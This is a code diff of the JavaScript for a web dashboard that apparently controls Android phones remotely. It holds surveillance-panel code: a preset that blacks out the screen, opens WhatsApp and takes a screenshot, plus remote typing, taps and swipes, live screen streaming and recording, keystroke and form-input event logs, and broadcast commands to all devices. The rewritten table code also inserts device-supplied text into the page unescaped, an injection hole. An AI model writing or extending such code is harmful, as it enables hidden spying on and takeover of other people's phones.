+                input.value = "ENABLE_BLACK_SCREEN;\nWAIT:1000;\nLAUNCH_APP:com.whatsapp;\nWAIT:2000;\nTAKE_SCREENSHOT";
+            } else if (type === 'black_screen_home') {
+                input.value = "ENABLE_BLACK_SCREEN;\nWAIT:500;\nHOME";
+            } else if (type === 'device_diagnostics') {
+                input.value = "GET_DEVICE_INFO;\nVIBRATE:300;\nOPEN_NOTIFICATIONS";
             }
         }
-        function toggleTheme() {
-            const current = document.documentElement.getAttribute('data-theme') === 'light' ? 'light' : 'dark';
-            const next = current === 'light' ? 'dark' : 'light';
-            localStorage.setItem('dashboardTheme', next);
-            applyTheme(next);
-        }
-        applyTheme(localStorage.getItem('dashboardTheme') || 'dark');
 
-        /* ---------------- Tabs ---------------- */
-        function switchTab(id) {
-            document.querySelectorAll('.tab-panel').forEach(p => p.classList.remove('active'));
-            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
-            document.getElementById(id).classList.add('active');
-            document.querySelector(`.tab-btn[data-tab="${id}"]`).classList.add('active');
-            localStorage.setItem('activeTab', id);
-        }
-        (function restoreTab() {
-            const saved = localStorage.getItem('activeTab');
-            if (saved && document.getElementById(saved)) switchTab(saved);
-        })();
-
-        /* ---------------- Toasts ---------------- */
-        function showToast(type, title, msg) {
-            const icons = { success: '✅', error: '⚠️', info: 'ℹ️' };
-            const stack = document.getElementById('toastStack');
-            const el = document.createElement('div');
-            el.className = `toast ${type}`;
-            el.innerHTML = `
-                <span class="t-icon">${icons[type] || 'ℹ️'}</span>
-                <div class="t-body">
-                    <div class="t-title">${escapeHtml(title)}</div>
-                    ${msg ? `<div class="t-msg">${escapeHtml(msg)}</div>` : ''}
-                </div>
-                <button class="t-close" onclick="dismissToast(this.parentElement)">✕</button>
-            `;
-            stack.appendChild(el);
-            setTimeout(() => dismissToast(el), 4200);
-        }
-        function dismissToast(el) {
-            if (!el || !el.parentElement) return;
-            el.classList.add('toast-out');
-            setTimeout(() => el.remove(), 220);
-        }
-
-        /* ---------------- Command Palette ---------------- */
-        const paletteActions = [
-            { label: 'Home', action: 'HOME', icon: '🏠' },
-            { label: 'Back', action: 'BACK', icon: '◀️' },
-            { label: 'Recents', action: 'RECENTS', icon: '🔳' },
-            { label: 'Lock Screen', action: 'LOCK_SCREEN', icon: '🔒' },
-            { label: 'Open Notifications', action: 'OPEN_NOTIFICATIONS', icon: '🔔' },
-            { label: 'Open Quick Settings', action: 'OPEN_QUICK_SETTINGS', icon: '⚙️' },
-            { label: 'Take Screenshot', action: 'TAKE_SCREENSHOT', icon: '📸' },
-            { label: 'Toggle Flashlight', action: 'TOGGLE_FLASHLIGHT', payload: 'toggle', icon: '🔦' },
-            { label: 'Find Ring / Alert Sound', action: 'PLAY_ALERT_SOUND', icon: '📢' },
-            { label: 'Vibrate', action: 'VIBRATE', payload: '500', icon: '📳' },
-            { label: 'Toggle Black Screen', action: 'TOGGLE_BLACK_SCREEN', icon: '🕶️' },
-            { label: 'Battery Status', action: 'GET_BATTERY_STATUS', icon: '🔋' },
-            { label: 'Device Specs', action: 'GET_DEVICE_INFO', icon: 'ℹ️' },
-            { label: 'Start Screen Stream', action: 'START_SCREEN_STREAM', icon: '▶️', goTab: 'tab-stream' },
-            { label: 'Stop Screen Stream', action: 'STOP_SCREEN_STREAM', icon: '⏹️' },
-            { label: 'Open WhatsApp', action: 'OPEN_APP', payload: 'com.whatsapp', icon: '💬' },
-            { label: 'Open Chrome', action: 'OPEN_APP', payload: 'com.android.chrome', icon: '🌐' },
-            { label: 'Open Settings', action: 'OPEN_APP', payload: 'com.android.settings', icon: '⚙️' },
-            { label: 'Go to Controls tab', goTab: 'tab-controls', icon: '🎛️' },
-            { label: 'Go to Live Stream tab', goTab: 'tab-stream', icon: '📱' },
-            { label: 'Go to History & Logs tab', goTab: 'tab-logs', icon: '📋' },
-            { label: 'Toggle theme', run: toggleTheme, icon: '🌓' },
-        ];
-        let cmdkSelectedIndex = 0;
-
-        function openCmdk() {
-            document.getElementById('cmdkOverlay').classList.add('open');
-            const input = document.getElementById('cmdkInput');
-            input.value = '';
-            renderCmdkResults();
-            setTimeout(() => input.focus(), 30);
-        }
-        function closeCmdk() {
-            document.getElementById('cmdkOverlay').classList.remove('open');
-        }
-        function renderCmdkResults() {
-            const q = document.getElementById('cmdkInput').value.toLowerCase().trim();
-            const results = paletteActions.filter(a => !q || a.label.toLowerCase().includes(q) || (a.action || '').toLowerCase().includes(q));
-            cmdkSelectedIndex = 0;
-            const box = document.getElementById('cmdkResults');
-            if (results.length === 0) {
-                box.innerHTML = `<div style="padding:20px; text-align:center; color:var(--text-sub); font-size:13px;">No matching commands</div>`;
+        function executeSequentialScript() {
+            const scriptText = document.getElementById('scriptPayloadInput').value.trim();
+            if (!scriptText) {
+                showToast('error', 'Empty Script', 'Please enter a valid command script payload.');
                 return;
             }
-            box.innerHTML = results.map((a, i) => `
-                <div class="cmdk-item ${i === 0 ? 'selected' : ''}" data-idx="${i}" onclick="runPaletteItem(${i})">
-                    <span>${a.icon || '▫️'}</span>
-                    <span>${escapeHtml(a.label)}</span>
-                    ${a.goTab ? '<span class="kbd-hint">go to tab</span>' : ''}
-                </div>
-            `).join('');
-            box.__results = results;
-        }
-        function runPaletteItem(i) {
-            const results = document.getElementById('cmdkResults').__results || [];
-            const item = results[i];
-            if (!item) return;
-            closeCmdk();
-            if (item.run) { item.run(); return; }
-            if (item.goTab) { switchTab(item.goTab); if (!item.action) return; }
-            if (item.action) sendDirectAction(item.action, item.payload || '');
-        }
-        function handleCmdkKey(e) {
-            const box = document.getElementById('cmdkResults');
-            const results = box.__results || [];
-            if (e.key === 'ArrowDown') {
-                e.preventDefault();
-                cmdkSelectedIndex = Math.min(cmdkSelectedIndex + 1, results.length - 1);
-                highlightCmdk();
-            } else if (e.key === 'ArrowUp') {
-                e.preventDefault();
-                cmdkSelectedIndex = Math.max(cmdkSelectedIndex - 1, 0);
-                highlightCmdk();
-            } else if (e.key === 'Enter') {
-                e.preventDefault();
-                runPaletteItem(cmdkSelectedIndex);
-            } else if (e.key === 'Escape') {
-                closeCmdk();
-            }
-        }
-        function highlightCmdk() {
-            document.querySelectorAll('.cmdk-item').forEach(el => el.classList.remove('selected'));
-            const el = document.querySelector(`.cmdk-item[data-idx="${cmdkSelectedIndex}"]`);
-            if (el) { el.classList.add('selected'); el.scrollIntoView({ block: 'nearest' }); }
+            sendDirectAction('EXECUTE_SCRIPT', scriptText);
         }
 
-        document.addEventListener('keydown', (e) => {
-            const tag = (document.activeElement && document.activeElement.tagName) || '';
-            const typing = tag === 'INPUT' || tag === 'TEXTAREA' || tag === 'SELECT';
-            if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'k') {
-                e.preventDefault();
-                openCmdk();
-                return;
-            }
-            if (e.key === 'Escape') { closeCmdk(); return; }
-            if (typing) return;
-            if (e.key.toLowerCase() === 'r') manualRefresh();
-        });
-
-        /* ---------------- Payload hints ---------------- */
-        const payloadHints = {
-            "OPEN_URL": "e.g. https://google.com",
-            "OPEN_APP": "Package name e.g. com.whatsapp or com.android.settings",
-            "DIAL_PHONE": "Phone number e.g. +1234567890",
-            "TOGGLE_FLASHLIGHT": "on / off / toggle",
-            "VIBRATE": "Duration in ms e.g. 500",
-            "SET_VOLUME": "Volume percentage 0 to 100",
-            "CLIPBOARD_COPY": "Text to copy to phone clipboard",
-            "CLICK_TEXT": "Target text on screen to tap",
-            "TYPE_TEXT": "Text to enter into active field",
-            "CLICK_XY": "Screen coordinates e.g. 500,1000",
-            "SWIPE": "Swipe path e.g. 500,1500,500,500",
-            "NOTIFY": "Message to display in phone notification"
-        };
-
-        function updatePayloadHint() {
-            const action = document.getElementById('action').value;
-            const hint = payloadHints[action] || "Optional parameters for action";
-            const input = document.getElementById('payload');
-            input.placeholder = hint;
-            document.getElementById('payloadHelp').innerText = hint;
+        function switchTab(tabId) {
+            document.querySelectorAll('.tab-btn').forEach(btn => {
+                btn.classList.toggle('active', btn.dataset.tab === tabId);
+            });
+            document.querySelectorAll('.tab-panel').forEach(panel => {
+                panel.classList.toggle('active', panel.id === tabId);
+            });
         }
 
-        function onGlobalDeviceChange() {
-            const select = document.getElementById('globalDeviceId');
-            globalDeviceId = select.value;
-            localStorage.setItem('selectedDeviceId', globalDeviceId);
-
-            const targetSelect = document.getElementById('targetDeviceId');
-            if (targetSelect) targetSelect.value = globalDeviceId;
-
-            updateStatsLabels();
-            showToast('info', 'Target changed', globalDeviceId === 'ALL' ? 'Now targeting all devices' : `Now targeting ${globalDeviceId}`);
-            fetchAllData();
+        function sendDirectAction(action, payload = "", btnElement = null) {
+            const deviceId = globalDeviceId || 'ALL';
+            fetch('/api/commands', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    targetDeviceId: deviceId,
+                    action: action,
+                    payload: payload
+                })
+            }).then(res => res.json()).then(data => {
+                showToast('success', 'Action Queued', `${action} sent to ${deviceId}`);
+                fetchAllData();
+            }).catch(err => {
+                showToast('error', 'Dispatch Failed', err.message);
+            });
         }
 
-        function updateStatsLabels() {
-            const eventsLabel = document.getElementById('statEventsLabel');
-            const commandsLabel = document.getElementById('statCommandsLabel');
-            if (globalDeviceId === 'ALL') {
-                if (eventsLabel) eventsLabel.innerText = "Total Events Logged (All Devices)";
-                if (commandsLabel) commandsLabel.innerText = "Pending Commands (All Devices)";
-            } else {
-                if (eventsLabel) eventsLabel.innerText = `Events Logged (${globalDeviceId})`;
-                if (commandsLabel) commandsLabel.innerText = `Pending Commands (${globalDeviceId})`;
-            }
-        }
-
-        function bumpStat(elId) {
-            const card = document.getElementById(elId);
-            if (!card) return;
-            card.classList.remove('flash');
-            void card.offsetWidth;
-            card.classList.add('flash');
-        }
-
-        function setServerStatus(online) {
-            const pill = document.getElementById('serverStatusPill');
-            if (online) {
-                pill.className = 'pill pill-online';
-                pill.innerHTML = '<span class="pill-dot"></span>SERVER ONLINE';
-            } else {
-                pill.className = 'pill pill-offline';
-                pill.innerHTML = '<span class="pill-dot"></span>CONNECTION LOST';
-            }
-        }
-
-        async function manualRefresh() {
-            const btn = document.getElementById('refreshBtn');
-            btn.classList.add('spinning');
-            await fetchAllData();
-            setTimeout(() => btn.classList.remove('spinning'), 400);
-        }
-
-        async function fetchAllData() {
-            try {
-                await Promise.all([fetchDevices(), fetchEvents(), fetchCommands(), checkScreenStreamStatus()]);
-                document.getElementById('lastUpdatedText').innerText = "Last updated: " + new Date().toLocaleTimeString();
-                if (consecutiveFetchFailures > 0) {
-                    consecutiveFetchFailures = 0;
-                    setServerStatus(true);
-                    showToast('success', 'Reconnected', 'Server connection restored.');
-                }
-            } catch (err) {
-                console.error("Error fetching data:", err);
-                consecutiveFetchFailures++;
-                if (consecutiveFetchFailures === 2) {
-                    setServerStatus(false);
-                    showToast('error', 'Connection lost', 'Retrying automatically…');
-                }
-            }
-        }
-
-        async function checkScreenStreamStatus() {
-            try {
-                const targetDeviceId = globalDeviceId;
-                const res = await fetch(`${API_BASE}/api/screen/status?deviceId=${encodeURIComponent(targetDeviceId)}`);
-                if (!res.ok) return;
-                const status = await res.json();
-                const badge = document.getElementById('streamStatusBadge');
-                const img = document.getElementById('screenImage');
-                const placeholder = document.getElementById('screenPlaceholder');
-
-                badge.dataset.live = status.isStreaming ? "1" : "0";
-
-                if (status.isStreaming) {
-                    badge.innerText = `LIVE STREAMING (${targetDeviceId})`;
-                    badge.style.backgroundColor = "rgba(var(--success-rgb), 0.18)";
-                    badge.style.color = "var(--success)";
-                    img.style.display = "block";
-                    placeholder.style.display = "none";
-                    img.src = `${API_BASE}/api/screen/latest?deviceId=${encodeURIComponent(targetDeviceId)}&t=${Date.now()}`;
-                } else {
-                    badge.innerText = targetDeviceId === 'ALL' ? "STANDBY" : `STANDBY (${targetDeviceId})`;
-                    badge.style.backgroundColor = "var(--border-color)";
-                    badge.style.color = "var(--text-sub)";
-                    img.style.display = "none";
-                    placeholder.style.display = "block";
-                }
-            } catch (e) {}
-        }
-
-        async function fetchDevices() {
-            const res = await fetch(`${API_BASE}/api/events/devices`);
-            const devices = await res.json();
-
-            document.getElementById('statDevices').innerText = devices.length;
-
-            const globalSelect = document.getElementById('globalDeviceId');
-            const targetSelect = document.getElementById('targetDeviceId');
-
-            const updateDropdown = (selectElem) => {
-                if (!selectElem) return;
-                const prevVal = selectElem.value || globalDeviceId;
-                selectElem.innerHTML = '<option value="ALL">ALL Connected Devices (Broadcast)</option>';
-                devices.forEach(dev => {
-                    const opt = document.createElement('option');
-                    opt.value = dev;
-                    opt.innerText = dev;
-                    selectElem.appendChild(opt);
-                });
-                if (prevVal && Array.from(selectElem.options).some(o => o.value === prevVal)) {
-                    selectElem.value = prevVal;
-                } else {
-                    selectElem.value = 'ALL';
-                }
-            };
-
-            updateDropdown(globalSelect);
-            updateDropdown(targetSelect);
-
-            globalDeviceId = globalSelect.value;
-            updateStatsLabels();
-        }
-
-        function matchesSearch(haystack, query) {
-            if (!query) return true;
-            return haystack.toLowerCase().includes(query.toLowerCase());
-        }
-
-        async function fetchEvents() {
-            const res = await fetch(`${API_BASE}/api/events`);
-            let events = await res.json();
-
-            if (globalDeviceId !== 'ALL') {
-                events = events.filter(e => e.deviceId === globalDeviceId);
-            }
-
-            document.getElementById('statEvents').innerText = events.length;
-
-            const searchInput = document.getElementById('eventsSearch');
-            const query = searchInput ? searchInput.value : '';
-            const filtered = query ? events.filter(e =>
-                matchesSearch(e.deviceId || '', query) ||
-                matchesSearch(e.eventType || '', query) ||
-                matchesSearch(e.text || '', query)
-            ) : events;
-
-            const tbody = document.getElementById('eventsTable');
-            if (filtered.length === 0) {
-                tbody.innerHTML = `<tr><td colspan="4" class="empty-state"><span class="emoji">🛰️</span>${query ? 'No events match your search' : 'No events received yet ' + (globalDeviceId !== 'ALL' ? 'for ' + escapeHtml(globalDeviceId) : '')}</td></tr>`;
-                isFirstEventsLoad = false;
-                return;
-            }
-
-            filtered.sort((a, b) => b.timestamp - a.timestamp);
-
-            const latestAlert = filtered.find(e => e.eventType === 'APP_LAUNCHED_ALERT');
-            if (latestAlert && latestAlert.timestamp > lastSeenAlertTimestamp) {
-                lastSeenAlertTimestamp = latestAlert.timestamp;
-                const banner = document.getElementById('appLaunchAlertBanner');
-                const details = document.getElementById('alertDetails');
-                const alertTime = document.getElementById('alertTime');
-
-                banner.style.display = 'block';
-                alertTime.innerText = new Date(latestAlert.timestamp).toLocaleTimeString();
-                details.innerText = latestAlert.text || `User opened app on ${latestAlert.deviceId}`;
-                if (!isFirstEventsLoad) {
-                    showToast('error', 'App launch detected', details.innerText);
-                }
-            }
-
-            const newKeys = new Set();
-            tbody.innerHTML = filtered.map(e => {
-                const key = `${e.timestamp}-${e.deviceId}-${e.eventType}`;
-                newKeys.add(key);
-                const isNew = !isFirstEventsLoad && !knownEventKeys.has(key);
-                const isAlert = e.eventType === 'APP_LAUNCHED_ALERT';
-                const isKeystroke = e.eventType === 'KEYSTROKE' || e.eventType === 'FORM_INPUT_FOCUSED';
-                let badgeStyle = 'background-color: var(--border-color); color: var(--text-main);';
-                if (isAlert) {
-                    badgeStyle = 'background-color: rgba(var(--danger-rgb), 0.2); color: var(--danger); border: 1px solid var(--danger); font-weight: bold;';
-                } else if (isKeystroke) {
-                    badgeStyle = 'background-color: var(--accent-soft); color: var(--accent-color); border: 1px solid var(--accent-color); font-weight: bold;';
-                }
-                return `
-                    <tr class="${isNew ? 'row-in' : ''}" ${isAlert ? 'style="background-color: rgba(var(--danger-rgb), 0.06);"' : (isKeystroke ? 'style="background-color: rgba(var(--accent-rgb), 0.04);"' : '')}>
-                        <td style="white-space: nowrap;">${new Date(e.timestamp).toLocaleTimeString()}</td>
-                        <td style="font-weight: 600; color: var(--accent-color);">${escapeHtml(e.deviceId || 'Unknown')}</td>
-                        <td><span class="status-badge" style="${badgeStyle}">${escapeHtml(e.eventType)}</span></td>
-                        <td><strong style="${isAlert ? 'color: var(--danger); font-size: 15px;' : (isKeystroke ? 'color: var(--accent-color);' : '')}">${escapeHtml(e.text || '')}</strong></td>
-                    </tr>
-                `;
-            }).join('');
-
-            knownEventKeys = newKeys;
-            isFirstEventsLoad = false;
-
-            renderMiniActivity(filtered.slice(0, 5));
-        }
-
-        function renderMiniActivity(events) {
-            const el = document.getElementById('miniActivityFeed');
-            if (!el) return;
-            if (!events || events.length === 0) {
-                el.innerHTML = `<div style="color: var(--text-sub);">No recent activity yet.</div>`;
-                return;
-            }
-            el.innerHTML = events.map(e => `
-                <div style="display:flex; justify-content:space-between; gap:8px; border-bottom:1px solid var(--border-soft); padding-bottom:8px;">
-                    <span style="color: var(--text-main); font-weight: 600;">${escapeHtml(e.eventType)}</span>
-                    <span style="color: var(--text-sub); white-space:nowrap;">${new Date(e.timestamp).toLocaleTimeString()}</span>
-                </div>
-            `).join('');
-        }
-
-        function setCommandFilter(status, btn) {
-            commandStatusFilter = status;
-            document.querySelectorAll('.filter-chip').forEach(c => c.classList.remove('active'));
-            btn.classList.add('active');
-            fetchCommands();
-        }
-
-        async function fetchCommands() {
-            const res = await fetch(`${API_BASE}/api/commands/all`);
-            let commands = await res.json();
-
-            if (globalDeviceId !== 'ALL') {
-                commands = commands.filter(c => c.targetDeviceId === globalDeviceId || c.targetDeviceId === 'ALL');
-            }
-
-            const pendingCount = commands.filter(c => c.status === 'PENDING').length;
-            const prevPending = document.getElementById('statCommands').innerText;
-            document.getElementById('statCommands').innerText = pendingCount;
-            if (String(pendingCount) !== prevPending) bumpStat('statCardCommands');
-
-            let filtered = commands;
-            if (commandStatusFilter !== 'ALL') {
-                filtered = filtered.filter(c => c.status === commandStatusFilter);
-            }
-            const searchInput = document.getElementById('commandsSearch');
-            const query = searchInput ? searchInput.value : '';
-            if (query) {
-                filtered = filtered.filter(c =>
-                    matchesSearch(c.targetDeviceId || '', query) ||
-                    matchesSearch(c.action || '', query) ||
-                    matchesSearch(c.payload || '', query)
-                );
-            }
-
-            const tbody = document.getElementById('commandsTable');
-            if (filtered.length === 0) {
-                tbody.innerHTML = `<tr><td colspan="4" class="empty-state"><span class="emoji">📭</span>${query || commandStatusFilter !== 'ALL' ? 'No commands match your filters' : 'No commands dispatched yet ' + (globalDeviceId !== 'ALL' ? 'for ' + escapeHtml(globalDeviceId) : '')}</td></tr>`;
-                isFirstCommandsLoad = false;
-                return;
-            }
-
-            filtered.sort((a, b) => b.timestamp - a.timestamp);
-
-            const newIds = new Set();
-            tbody.innerHTML = filtered.map(c => {
-                const id = c.id != null ? c.id : `${c.timestamp}-${c.action}-${c.targetDeviceId}`;
-                newIds.add(id);
-                const isNew = !isFirstCommandsLoad && !knownCommandIds.has(id);
-                return `
-                <tr class="${isNew ? 'row-in' : ''}">
-                    <td style="font-weight: 500;">${escapeHtml(c.targetDeviceId || 'ALL')}</td>
-                    <td><strong>${escapeHtml(c.action)}</strong> ${c.payload ? `<br><small style="color: var(--text-sub);">${escapeHtml(c.payload)}</small>` : ''}</td>
-                    <td><span class="status-badge status-${c.status}">${c.status === 'PENDING' ? '⏳' : '✅'} ${escapeHtml(c.status)}</span></td>
-                    <td style="white-space: nowrap;">${new Date(c.timestamp).toLocaleTimeString()}</td>
-                </tr>
-            `;
-            }).join('');
-
-            knownCommandIds = newIds;
-            isFirstCommandsLoad = false;
-        }
-
-        async function dispatchCommand(e) {
+        function dispatchCommand(e) {
             e.preventDefault();
-            const targetDeviceId = globalDeviceId;
             const action = document.getElementById('action').value;
             const payload = document.getElementById('payload').value;
-            const btn = document.getElementById('dispatchBtn');
-            const originalText = btn.innerText;
-            btn.disabled = true;
-            btn.innerText = '⏳ Queuing…';
-            const ok = await postCommand(targetDeviceId, action, payload);
-            btn.disabled = false;
-            btn.innerText = originalText;
-            if (ok) {
-                document.getElementById('payload').value = '';
-                showToast('success', 'Command queued', `${action} → ${targetDeviceId}`);
-            }
+            sendDirectAction(action, payload);
         }
 
-        function spawnRipple(el) {
-            if (!el || !el.classList) return;
-            const ripple = document.createElement('span');
-            ripple.className = 'ripple';
-            const size = Math.max(el.offsetWidth, el.offsetHeight);
-            ripple.style.width = ripple.style.height = size + 'px';
-            ripple.style.left = (el.offsetWidth / 2 - size / 2) + 'px';
-            ripple.style.top = (el.offsetHeight / 2 - size / 2) + 'px';
-            el.appendChild(ripple);
-            setTimeout(() => ripple.remove(), 600);
+        function updatePayloadHint() {}
+        function onGlobalDeviceChange() {
+            globalDeviceId = document.getElementById('globalDeviceId').value;
+            localStorage.setItem('selectedDeviceId', globalDeviceId);
         }
-
-        async function sendDirectAction(actionName, payloadVal = "", btnEl = null) {
-            const targetDeviceId = globalDeviceId;
-            if (btnEl) {
-                spawnRipple(btnEl);
-                btnEl.classList.add('is-loading');
-            }
-            const ok = await postCommand(targetDeviceId, actionName, payloadVal);
-            if (btnEl) {
-                btnEl.classList.remove('is-loading');
-                if (ok) {
-                    btnEl.classList.add('is-success');
-                    setTimeout(() => btnEl.classList.remove('is-success'), 700);
-                }
-            }
-            if (ok) {
-                showToast('success', actionName.replace(/_/g, ' '), targetDeviceId === 'ALL' ? 'Sent to all devices' : `Sent to ${targetDeviceId}`);
-            }
-        }
-
-        async function sendTypeText() {
+        function manualRefresh() { fetchAllData(); }
+        function dismissAlertBanner() { document.getElementById('appLaunchAlertBanner').style.display = 'none'; }
+        function sendTypeText() {
             const input = document.getElementById('typeTextInput');
-            const text = input.value.trim();
-            if (text) {
-                await sendDirectAction('TYPE_TEXT', text);
+            if (input.value) {
+                sendDirectAction('TYPE_TEXT', input.value);
                 input.value = '';
             }
         }
 
-        async function postCommand(targetDeviceId, action, payload) {
-            try {
-                const res = await fetch(`${API_BASE}/api/commands`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        targetDeviceId: targetDeviceId,
-                        action: action,
-                        payload: payload
-                    })
-                });
+        function showToast(type, title, msg) {
+            const stack = document.getElementById('toastStack');
+            const toast = document.createElement('div');
+            toast.className = 'toast';
+            toast.innerHTML = `<strong>${type.toUpperCase()}: ${title}</strong> - ${msg}`;
+            stack.appendChild(toast);
+            setTimeout(() => toast.remove(), 3500);
+        }
 
-                if (res.ok) {
-                    fetchAllData();
-                    return true;
-                } else {
-                    showToast('error', 'Command failed', 'The server rejected this command.');
-                    return false;
+        function fetchAllData() {
+            fetch('/api/events').then(r => r.json()).then(events => {
+                document.getElementById('statEvents').innerText = events.length;
+                const tbody = document.getElementById('eventsTable');
+                if (events.length > 0) {
+                    tbody.innerHTML = events.slice(-30).reverse().map(e => `
+                        <tr>
+                            <td>${new Date(e.timestamp).toLocaleTimeString()}</td>
+                            <td><code>${e.deviceId}</code></td>
+                            <td><strong style="color: var(--accent-color);">${e.eventType}</strong></td>
+                            <td>${e.content}</td>
+                        </tr>
+                    `).join('');
                 }
-            } catch (err) {
-                showToast('error', 'Connection error', err.message);
-                return false;
-            }
-        }
+            }).catch(() => {});
 
-        /* ---------------- Touch / gesture handling ---------------- */
-        let isMouseDown = false;
-        let dragStartX = 0;
-        let dragStartY = 0;
-        let dragStartTime = 0;
-        let dragStartClientX = 0;
-        let dragStartClientY = 0;
-
-        function getScaledCoordinates(event) {
-            const img = document.getElementById('screenImage');
-            if (!img || img.style.display === "none" || !img.naturalWidth || !img.naturalHeight) return null;
-
-            const rect = img.getBoundingClientRect();
-            const containerWidth = rect.width;
-            const containerHeight = rect.height;
-
-            const naturalAspect = img.naturalWidth / img.naturalHeight;
-            const containerAspect = containerWidth / containerHeight;
-
-            let renderWidth, renderHeight, offsetX, offsetY;
-
-            if (containerAspect > naturalAspect) {
-                renderHeight = containerHeight;
-                renderWidth = containerHeight * naturalAspect;
-                offsetX = (containerWidth - renderWidth) / 2;
-                offsetY = 0;
-            } else {
-                renderWidth = containerWidth;
-                renderHeight = containerWidth / naturalAspect;
-                offsetX = 0;
-                offsetY = (containerHeight - renderHeight) / 2;
-            }
-
-            const clickX = event.clientX - rect.left - offsetX;
-            const clickY = event.clientY - rect.top - offsetY;
-
-            if (clickX < 0 || clickX > renderWidth || clickY < 0 || clickY > renderHeight) {
-                return null;
-            }
-
-            const scaledX = Math.round((clickX / renderWidth) * img.naturalWidth);
-            const scaledY = Math.round((clickY / renderHeight) * img.naturalHeight);
-            return { x: scaledX, y: scaledY };
-        }
-
-        function spawnTapRipple(clientX, clientY) {
-            const container = document.getElementById('screenContainer');
-            const rect = container.getBoundingClientRect();
-            const ripple = document.createElement('div');
-            ripple.className = 'tap-ripple';
-            ripple.style.left = (clientX - rect.left) + 'px';
-            ripple.style.top = (clientY - rect.top) + 'px';
-            container.appendChild(ripple);
-            setTimeout(() => ripple.remove(), 500);
-        }
-
-        function handleMouseDown(event) {
-            const coords = getScaledCoordinates(event);
-            if (coords) {
-                isMouseDown = true;
-                dragStartX = coords.x;
-                dragStartY = coords.y;
-                dragStartClientX = event.clientX;
-                dragStartClientY = event.clientY;
-                dragStartTime = Date.now();
-            }
-        }
-
-        function handleMouseMove(event) {}
-
-        function handleMouseUp(event) {
-            if (!isMouseDown) return;
-            isMouseDown = false;
-
-            const endCoords = getScaledCoordinates(event);
-            if (!endCoords) return;
-
-            const deltaX = Math.abs(endCoords.x - dragStartX);
-            const deltaY = Math.abs(endCoords.y - dragStartY);
-            const duration = Date.now() - dragStartTime;
-
-            if (deltaX < 15 && deltaY < 15) {
-                spawnTapRipple(dragStartClientX, dragStartClientY);
-                sendDirectAction('CLICK_XY', `${dragStartX},${dragStartY}`);
-            } else {
-                sendDirectAction('SWIPE', `${dragStartX},${dragStartY},${endCoords.x},${endCoords.y},${Math.max(duration, 200)}`);
-            }
-        }
-
-        function handleMouseLeave(event) {
-            isMouseDown = false;
-        }
-
-        let lastWheelTime = 0;
-        function handleWheelScroll(event) {
-            event.preventDefault();
-            const now = Date.now();
-            if (now - lastWheelTime < 400) return;
-            lastWheelTime = now;
-
-            const coords = getScaledCoordinates(event);
-            if (!coords) return;
-
-            const img = document.getElementById('screenImage');
-            const centerX = coords.x;
-            const scrollDistance = 400;
-
-            if (event.deltaY > 0) {
-                const startY = Math.min(coords.y + scrollDistance, img.naturalHeight - 100);
-                const endY = Math.max(coords.y - scrollDistance, 100);
-                sendDirectAction('SWIPE', `${centerX},${startY},${centerX},${endY},250`);
-            } else {
-                const startY = Math.max(coords.y - scrollDistance, 100);
-                const endY = Math.min(coords.y + scrollDistance, img.naturalHeight - 100);
-                sendDirectAction('SWIPE', `${centerX},${startY},${centerX},${endY},250`);
-            }
-        }
-
-        /* ---------------- Screen recording ---------------- */
-        let mediaRecorder = null;
-        let recordedChunks = [];
-        let isRecordingScreen = false;
-        let recordStartTime = 0;
-        let recordTimerInterval = null;
-
-        function drawFrameToCanvas() {
-            const img = document.getElementById('screenImage');
-            const canvas = document.getElementById('recordCanvas');
-            if (img && img.naturalWidth && img.naturalHeight) {
-                canvas.width = img.naturalWidth;
-                canvas.height = img.naturalHeight;
-                const ctx = canvas.getContext('2d');
-                ctx.drawImage(img, 0, 0);
-            }
-        }
-
-        function toggleScreenRecording() {
-            if (!isRecordingScreen) {
-                startRecording();
-            } else {
-                stopRecording();
-            }
-        }
-
-        function isStreamLive() {
-            return document.getElementById('streamStatusBadge').dataset.live === "1";
-        }
-
-        function startRecording() {
-            if (!isStreamLive()) {
-                showToast('error', 'Stream not live', 'Please start the live stream first before recording.');
-                return;
-            }
-
-            const canvas = document.getElementById('recordCanvas');
-            drawFrameToCanvas();
-
-            const stream = canvas.captureStream(10);
-            recordedChunks = [];
-
-            try {
-                const options = { mimeType: 'video/webm;codecs=vp9' };
-                mediaRecorder = new MediaRecorder(stream, options);
-            } catch (e) {
-                mediaRecorder = new MediaRecorder(stream);
-            }
-
-            mediaRecorder.ondataavailable = (event) => {
-                if (event.data && event.data.size > 0) {
-                    recordedChunks.push(event.data);
+            fetch('/api/commands/all').then(r => r.json()).then(cmds => {
+                document.getElementById('statCommands').innerText = cmds.filter(c => c.status === 'PENDING').length;
+                const tbody = document.getElementById('commandsTable');
+                if (cmds.length > 0) {
+                    tbody.innerHTML = cmds.slice(-30).reverse().map(c => `
+                        <tr>
+                            <td><code>${c.targetDeviceId}</code></td>
+                            <td><strong>${c.action}</strong></td>
+                            <td><span class="pill ${c.status === 'EXECUTED' ? 'pill-online' : 'pill-offline'}">${c.status}</span></td>
+                            <td>${new Date(c.timestamp).toLocaleTimeString()}</td>
+                        </tr>
+                    `).join('');
                 }
-            };
-
-            mediaRecorder.onstop = () => {
-                downloadRecordedVideo();
-            };
-
-            mediaRecorder.start(250);
-            isRecordingScreen = true;
-            recordStartTime = Date.now();
-
-            document.getElementById('recordingBadge').style.display = 'flex';
-            const btn = document.getElementById('recordToggleBtn');
-            btn.innerText = "⏹ Stop & Save Video";
-            btn.style.backgroundColor = "var(--success)";
-            btn.style.color = "#01230e";
-
-            recordTimerInterval = setInterval(updateRecordTimer, 1000);
-            updateRecordTimer();
-            showToast('info', 'Recording started', 'Capturing the live stream in your browser.');
+            }).catch(() => {});
         }
 
-        function stopRecording() {
-            if (mediaRecorder && isRecordingScreen) {
-                mediaRecorder.stop();
-                isRecordingScreen = false;
-                clearInterval(recordTimerInterval);
-
-                document.getElementById('recordingBadge').style.display = 'none';
-                const btn = document.getElementById('recordToggleBtn');
-                btn.innerText = "🔴 Start Screen Recording";
-                btn.style.backgroundColor = "var(--danger)";
-                btn.style.color = "#fff";
-            }
-        }
-
-        function updateRecordTimer() {
-            const elapsedSec = Math.floor((Date.now() - recordStartTime) / 1000);
-            const mins = String(Math.floor(elapsedSec / 60)).padStart(2, '0');
-            const secs = String(elapsedSec % 60).padStart(2, '0');
